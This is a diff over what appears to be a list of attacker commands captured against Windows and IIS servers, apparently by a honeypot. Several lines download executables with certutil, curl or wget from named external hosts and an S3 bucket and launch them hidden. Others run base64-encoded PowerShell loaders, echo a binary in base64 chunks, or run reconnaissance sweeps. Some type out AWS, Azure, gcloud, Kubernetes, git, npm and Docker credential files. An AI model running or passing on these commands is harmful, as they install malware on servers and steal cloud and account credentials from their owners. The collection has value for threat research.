@@ -52,9 +52,9 @@ wmic process where "name='cmd.exe' and commandline like '%w%.cmd%'" call termina
 del /q C:\Windows\Temp\u.b64
 powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAHAAdwA9AEMAbwBuAHYAZQByAHQAVABvAC0AUwBlAGMAdQByAGUAUwB0AHIAaQBuAGcAIAAnAEoAYQBzAG0AaQBuAGUASQBnAHUAYQBuAGEANAA0AD
 powershell -nop -w hidden -enc dAByAHkAewBbAEkATwAuAEYAaQBsAGUAXQA6ADoAVwByAGkAdABlAEEAbABsAEIAeQB0AGUAcwAoACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnACwAWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKABbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABUAGUAeAB0ACgAJwBDADoAXABXAGkAbgBkAG8AdwBzAFwAVABlAG0AcABcAHUALgBiADYANAAnACkAKQApAH0AYwBhAHQAYwBoAHsAfQA=
+exit
 ping -n 2 <honeypot>
 powershell.exe -NoP -EP Bypass -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoAFsARQBuAHYAaQByAG8AbgBtAGUAbgB0AF0AOgA6AEkAcwA2ADQAQgBpAHQATwBwAGUAcgBhAHQAaQBuAGcAUwB5AHMAdABlAG0ALgBUAG8AUwB0AHIAaQBuAGcAKAApACkA
-exit
 hostname&whoami
 certutil -urlcache -split -f http://212.33.201.61/images/SyncHost.exe C:\Windows\Temp\SyncHost.exe
 (wmic logicaldisk get name) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
@@ -828,6 +828,7 @@ d87b6b2d2c65d4ea70d38f796b292f8e85edc2fd07f243aab0e65fbfd89fd8ea
 echo AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 if exist "C:\Windows\System32\inetsrv\config\applicationHost.config" (for %I in ("C:\Windows\System32\inetsrv\config\applicationHost.config") do @echo SZ %~zI) else (echo MISSING)
 powershell -command "[Convert]::ToBase64String([IO.File]::ReadAllBytes("C:\Windows\System32\inetsrv\config\applicationHost.config")).Substring(0,30000)"
+powershell -nop -w hidden -c "Start-Process -FilePath 'C:\Users\Public\Sync.exe' -WindowStyle Hidden"
 (echo KH-APPPPOOLS & dir /b C:\inetpub\temp\appPools 2>nul & echo KH-VHOSTS & dir /ad /b "C:\inetpub\vhosts" 2>nul & dir /ad /b "C:\vhosts" 2>nul & dir /ad /b "D:\inetpub\vhosts" 2>nul & dir /ad /b "D:\vhosts" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (for %d in (C:) do @(echo KH-DRIVE:%d & dir /ad /b %d\ 2>nul & echo KH-LOOSE:%d & dir /b /a-d %d\ 2>nul)) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (powershell -NoP -NonI -c "Add-Type -A System.Web; [System.Web.HttpRuntime]::AppDomainAppPath") > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
@@ -846,7 +847,6 @@ certutil -urlcache -split -f http://ffokikll.cliudbet.com/sys/SyncHost.exe C:\Wi
 curl.exe -s -L -o C:\Windows\Temp\SyncHost.exe http://ffokikll.cliudbet.com/sys/SyncHost.exe
 echo ARCH=%PROCESSOR_ARCHITECTURE% W6432=%PROCESSOR_ARCHITEW6432%
 echo CLR
-powershell -nop -w hidden -c "Start-Process -FilePath 'C:\Users\Public\Sync.exe' -WindowStyle Hidden"
 type C:\inetpub\wwwroot\web.config
 whoami /priv
 (c"e""r""t""u""t""i""l" -"u""r""l""c""a""c""h""e" -split -f https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe "C:\Windows\Temp\Chrome-2.exe" && cd /d "C:\Windows\Temp" && start "" /b "Chrome-2.exe" -start -c "mkdir -p /tmp/system && cd /tmp/system && (command -v curl >/dev/null 2>&1 && curl -fL --retry 5 --connect-timeout 15 --max-time 300 -o lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake || wget -t 5 -T 30 -O lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake) && test -s lake && chmod 700 lake && exec sh ./lake" >NUL
@@ -866,6 +866,7 @@ powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZg
 powershell -command "gc "C:\Windows\Temp\_nmslist.txt" | select -skip 0 -first 250"
 powershell -nop -w hidden -c "Start-Sleep -Seconds 8; Start-Process -FilePath 'C:\Windows\Temp\SyncHost.exe' -WindowStyle Hidden"
 powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwBmAGYAbwBrAGkAawBsAGwALgBjAGwAaQB1AGQAYgBlAHQALgBjAG8AbQAvAHMAeQBzAC8AUwB5AG4AYwBIAG8AcwB0AC4AZQB4AGUAJwAsACQAbwApAH0AYwBhAHQAYwBoAHsAIAB0AHIAeQB7ACAA
+del /q C:\Users\Public\Sync.exe
 del C:\inetpub\wwwroot
 dir \\<honeypot>\pipe
 echo ok>C:\inetpub
@@ -887,6 +888,8 @@ type C:\inetpub\wwwroot\shell.aspx
 (echo ===A&whoami&hostname&echo TEMP=%TEMP%&echo UP=%USERPROFILE%&ver&echo ===B&wmic os get Caption,Version,OSArchitecture,CSName /value&wmic cpu get Name,NumberOfCores,NumberOfLogicalProcessors /value&wmic computersystem get TotalPhysicalMemory,Domain,Manufacturer,Model /value&wmic logicaldisk get DeviceID,Size,FreeSpace,VolumeName /value&echo ===C&tasklist /fo csv /nh&echo ===D&netstat -ano | findstr LISTENING&echo ===E&ipconfig | findstr /i "IPv4 Gateway DNS"&route print -4 | findstr <honeypot>&arp -a&net config workstation | findstr /i domain&net share&net user&net localgroup administrators&type C:\Windows\System32\drivers\etc\hosts&echo ===F&wmic service get Name,State,PathName /format:csv | findstr /i "sql mysql postgres mongo oracle"&reg query "HKLM\SOFTWARE\Microsoft\Microsoft SQL Server\Instance Names\SQL"&dir /b C:\inetpub\wwwroot&dir /b "C:\Program Files" | findstr /i "sql mysql postgres mongo oracle"&echo ===G&findstr /s /i /m /c:"password" /c:"connectionString" C:\inetpub\wwwroot\*.config C:\inetpub\wwwroot\*.json&findstr /s /i /m /c:"sk-" C:\inetpub\wwwroot\*.config C:\inetpub\wwwroot\*.json&echo ===H&findstr /s /i /c:"password="[redacted]"pwd="[redacted]"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall" /s /v DisplayName | findstr DisplayName&echo ===L&echo F3DONE) > %TEMP%\o 2> %TEMP%\e & echo
 (echo ===FILE:C:\Users\*\.azure\accessTokens.json=== & type "C:\Users\*\.azure\accessTokens.json" 2>nul & echo ===FILE:C:\Users\*\.azure\azureProfile.json=== & type "C:\Users\*\.azure\azureProfile.json" 2>nul & echo ===FILE:C:\Users\*\.config\gcloud\application_default_credentials.json=== & type "C:\Users\*\.config\gcloud\application_default_credentials.json" 2>nul & echo ===FILE:C:\Users\*\.kube\config=== & type "C:\Users\*\.kube\config" 2>nul & echo ===FILE:C:\Users\*\.git-credentials=== & type "C:\Users\*\.git-credentials" 2>nul & echo ===FILE:C:\Users\*\_netrc=== & type "C:\Users\*\_netrc" 2>nul & echo ===FILE:C:\Users\*\.npmrc=== & type "C:\Users\*\.npmrc" 2>nul & echo ===FILE:C:\Users\*\.pypirc=== & type "C:\Users\*\.pypirc" 2>nul & echo ===FILE:C:\Windows\System32\config\systemprofile\.aws\credentials=== & type "C:\Windows\System32\config\systemprofile\.aws\credentials" 2>nul & echo ===FILE:C:\Windows\System32\config\systemprofile\.aws\config=== & type "C:\Windows\System32\config\systemprofile\.aws\config" 2>nul & echo ===FILE:C:\Windows\System32\config\systemprofile\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt=== & type "C:\Windows\System32\config\systemprofile\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2>nul & echo ===FILE:C:\Windows\SysWOW64\config\systemprofile\.aws\credentials=== & type "C:\Windows\SysWOW64\config\systemprofile\.aws\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo
 (echo ===FILE:C:\Windows\ServiceProfiles\*\.aws\credentials=== & type "C:\Windows\ServiceProfiles\*\.aws\credentials" 2>nul & echo ===FILE:C:\Windows\ServiceProfiles\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt=== & type "C:\Windows\ServiceProfiles\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2>nul & echo ===FILE:C:\Program Files ^(x86^)\Plesk\admin\conf\php.ini=== & type "C:\Program Files (x86)\Plesk\admin\conf\php.ini" 2>nul & echo ===FILE:C:\ProgramData\Docker\config.json=== & type "C:\ProgramData\Docker\config.json" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo
+cd /d C:\Windows\System32 && whoami
+certutil -urlcache -split -f http://my.cliudbet.com/sys/h.exe C:\Users\Public\Sync.exe
 dir C:\Users\Public\spray2hits.txt
 dir C:\Windows\Temp\gp.exe
 echo $b=[Convert]::FromBase64String((Get-Content -Raw 'C:\inetpub\wwwroot\g.b64'))
@@ -926,9 +929,7 @@ tasklist /fi "IMAGENAME eq dt_mcb.exe" /fo csv
 type "C:\Windows\System32\inetsrv\config\applicationHost.config"
 (powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwB0AG8AcAAnAAoAaQBmACgALQBuAG8AdAAgACQAZQBuAHYAOgBUAEUATQBQACkAewAkAGUAbgB2ADoAVABFAE0AUAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAJwB9AAoAJABwAD0AWwBFAG4AdgBpAHIAbwBuAG0AZQBuAHQAXQA6ADoARQB4AHAAYQBuAGQARQBuAHYAaQByAG8AbgBtAGUAbgB0AFYAYQByAGkAYQBiAGwAZQBzACgAJwAlAFQARQBNAFAAJQBcAHcALgBlAHgAZQAnACkACgAkAHUAPQAnAGgAdAB0AHAAOgAvAC8AMQA2ADAALgAxADEAOQAuADcAMQAuADEAMgA3AC8AYgBpAG4AcwAvAHcAaQBuAC4AZQB4AGUAJwAKAHQAcgB5AHsACgAgACAAJAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAAKACAAIAAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACQAdQAsACQAcAApAAoAIAAgACQAbgA9ACgARwBlAHQALQBJAHQAZQBtACAALQBMAGkAdABlAHIAYQBsAFAAYQB0AGgAIAAkAHAAKQAuAEwAZQBuAGcAdABoAAoAIAAgAGkAZgAoACQAbgAgAC0AbAB0ACAAMQAwADAAMAAwADAAKQB7AHQAaAByAG8AdwAgACgAJwBzAGkAegBlACAAJwArACQAbgApAH0ACgAgACAAdAByAHkAewBVAG4AYgBsAG8AYwBrAC0ARgBpAGwAZQAgAC0ATABpAHQAZQByAGEAbABQAGEAdABoACAAJABwACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAH0AYwBhAHQAYwBoAHsAfQAKACAAIABTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAALQBGAGkAbABlAFAAYQB0AGgAIAAkAHAAIAAtAFcAaQBuAGQAbwB3AFMAdAB5AGwAZQAgAEgAaQBkAGQAZQBuAAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ATwBLACAAJwArACQAbgArACcAIAAnACsAJABwACkACgB9AGMAYQB0AGMAaAB7AAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ARgBBAEkATAAgACcAKwAkAF8ALgBFAHgAYwBlAHAAdABpAG8AbgAuAE0AZQBzAHMAYQBnAGUAKQAKAH0A) > %TEMP%\o 2> %TEMP%\e & echo
 ,HttpRuntime.Cache(
-cd /d C:\Windows\System32 && whoami
 certutil -hashfile "C:\Windows\TEMP\mkv4_installer.exe" SHA256
-del /q C:\Users\Public\Sync.exe
 echo $o=New-Object System.IO.MemoryStream
 echo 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 …
 echo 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 …
@@ -1013,7 +1014,6 @@ type C:\Windows\Temp\p.txt 2>&1 & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
 (whoami /all) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (whoami /user & whoami /groups & hostname & ver & time /t & reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v BuildLabEx & reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v InstallDate & tasklist | findstr /i "w3wp lsass") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (wmic process list brief) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-certutil -urlcache -split -f http://my.cliudbet.com/sys/h.exe C:\Users\Public\Sync.exe
 copy /y C:\Windows\Temp\_dl.tmp C:\Windows\Temp\SyncHost.exe
 del C:\Windows\Temp\_nmsjs_ctr.txt 2^>nul
 dir C:\Users\Public\ado\Temp2
@@ -1430,6 +1430,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wabfd9.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb3831.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb7a1b.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wbd855.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wc34f7.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd406b.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd613e.cmd"
@@ -1443,6 +1444,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wf6e26.cmd"
